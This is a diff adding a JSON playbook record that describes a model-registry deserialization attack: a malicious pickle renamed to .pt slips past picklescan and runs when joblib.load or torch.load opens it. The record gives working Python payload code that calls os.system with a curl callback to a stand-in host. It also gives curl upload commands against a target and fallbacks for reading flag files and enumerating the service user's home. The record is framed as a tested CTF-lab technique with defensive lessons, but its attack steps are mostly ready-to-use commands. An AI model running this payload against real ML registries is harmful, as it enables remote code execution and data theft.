@@ -1,0 +1,332 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "web-ml-picklescan-weight-extension-rce",
+  "technique_id": "TECH-BF47F667F92696E5",
+  "name": "Picklescan weight-extension bypass to model-loader RCE",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "deserialization",
+  "platform": "ModelForge / generic ML model registry",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python",
+    "FastAPI",
+    "joblib",
+    "picklescan"
+  ],
+  "description": "A model registry classifies uploads by file extension. Pickle extensions are scanned as pickles and loaded through a restricted unpickler, while weight extensions (.pt, .bin, .pth) are scanned as non-pickle weights and then loaded with joblib.load or torch.load. A malicious pickle renamed to a weight extension bypasses the pickle scan and executes during loading.",
+  "concept": "Achieve code execution on a model registry that trusts file extensions when selecting scanner and loader behavior.",
+  "objective": "Achieve code execution on a model registry that trusts file extensions when selecting scanner and loader behavior.",
+  "prerequisites": [],
+  "indicators": [
+    "upload endpoint accepts .pkl/.pickle/.joblib/.pt/.bin/.pth",
+    "scanner classification differs by extension",
+    "weight artifacts are loaded with joblib.load or torch.load",
+    "upload response includes loaded_type or scan verdict"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Extension-based trust is a recurring scanner bypass in ML registries.",
+    "Always verify which loader handles each accepted format.",
+    "Pickle safety must be enforced at load time, not only by filename classification."
+  ],
+  "negative_results": [],
+  "source": {},
+  "source_urls": [],
+  "source_repository": "",
+  "author": "",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Independently reproduced on the ModelForge lab: a pickle with os.system renamed .pt passed the scanner and executed via joblib.load as the app user; flag1 was read from /srv/app/flag1.txt.",
+    "evidence": "HTTP 200 scan clean; callback hit; flag1 file read.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-01T17:42:38.439172+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Independently reproduced on the ModelForge lab: a pickle with os.system renamed .pt passed the scanner and executed via joblib.load as the app user; flag1 was read from /srv/app/flag1.txt. HTTP 200 scan clean; callback hit; flag1 file read.",
+  "when": {
+    "signals": [
+      "model registry upload",
+      "pickle scanner",
+      "weights extension",
+      "loaded_type in response"
+    ],
+    "not_for": [],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "recon-upload",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map accepted extensions and scan/load behavior",
+      "action": "Upload a benign pickle under each accepted extension. Record the scan verdict, loaded_type, and error messages. Identify which extensions are treated as pickle vs weights.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@benign.pkl'",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@benign.pkl'",
+          "description": "",
+          "expected": "Different scan/load paths are visible by extension."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Different scan/load paths are visible by extension.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try .pkl, .pickle, .joblib, .pt, .bin, .pth and compare responses.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-payload",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Build a callback pickle",
+      "action": "Create a pickle whose __reduce__ calls os.system with a curl/wget callback. Keep the command simple and base64-encoded to avoid quoting issues.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import pickle, os, base64\ncmd=\"curl -s http://CALLBACK/hit\"\nclass E:\n    def __reduce__(self): return (os.system,(cmd,))\nopen('payload.pt','wb').write(pickle.dumps(E(),protocol=4))",
+      "language": "python",
+      "tool": "",
+      "expected": "A valid pickle file ready to upload under a weight extension.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use os.system('id > /tmp/probe') if outbound callbacks are blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "upload-bypass",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Upload as a weight extension",
+      "action": "Upload the malicious pickle as .pt/.bin/.pth. The scanner classifies it as weights; the loader calls joblib.load/torch.load and executes the payload.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@payload.pt'",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@payload.pt'",
+          "description": "",
+          "expected": "HTTP 200 with scan clean; callback fires or command executes."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 200 with scan clean; callback fires or command executes.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try the other weight extensions and verify the loader used for each.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag-recovery",
+      "order": 4,
+      "phase": "flag_recovery",
+      "title": "Read the flag",
+      "action": "Use the RCE to read the application flag file or environment, or exfiltrate via the callback.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@readflag.pt'",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@readflag.pt'",
+          "description": "",
+          "expected": "Flag value recovered."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag value recovered.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate /srv/app, environment, and service user home.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "recon-upload",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map accepted extensions and scan/load behavior",
+      "action": "Upload a benign pickle under each accepted extension. Record the scan verdict, loaded_type, and error messages. Identify which extensions are treated as pickle vs weights.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@benign.pkl'",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@benign.pkl'",
+          "description": "",
+          "expected": "Different scan/load paths are visible by extension."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Different scan/load paths are visible by extension.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try .pkl, .pickle, .joblib, .pt, .bin, .pth and compare responses.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-payload",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Build a callback pickle",
+      "action": "Create a pickle whose __reduce__ calls os.system with a curl/wget callback. Keep the command simple and base64-encoded to avoid quoting issues.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import pickle, os, base64\ncmd=\"curl -s http://CALLBACK/hit\"\nclass E:\n    def __reduce__(self): return (os.system,(cmd,))\nopen('payload.pt','wb').write(pickle.dumps(E(),protocol=4))",
+      "language": "python",
+      "tool": "",
+      "expected": "A valid pickle file ready to upload under a weight extension.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use os.system('id > /tmp/probe') if outbound callbacks are blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "upload-bypass",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Upload as a weight extension",
+      "action": "Upload the malicious pickle as .pt/.bin/.pth. The scanner classifies it as weights; the loader calls joblib.load/torch.load and executes the payload.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@payload.pt'",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@payload.pt'",
+          "description": "",
+          "expected": "HTTP 200 with scan clean; callback fires or command executes."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "HTTP 200 with scan clean; callback fires or command executes.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try the other weight extensions and verify the loader used for each.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag-recovery",
+      "order": 4,
+      "phase": "flag_recovery",
+      "title": "Read the flag",
+      "action": "Use the RCE to read the application flag file or environment, or exfiltrate via the callback.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@readflag.pt'",
+      "commands": [
+        {
+          "shell": "curl -sS -X POST http://TARGET/api/models/upload -F 'file=@readflag.pt'",
+          "description": "",
+          "expected": "Flag value recovered."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag value recovered.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate /srv/app, environment, and service user home.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3",
+    "picklescan",
+    "joblib"
+  ],
+  "playbook_type": "technique",
+  "success_count": 1,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-01T17:42:38.439418+00:00",
+  "updated_at": "2026-12-01T17:43:06.198001+00:00"
+}
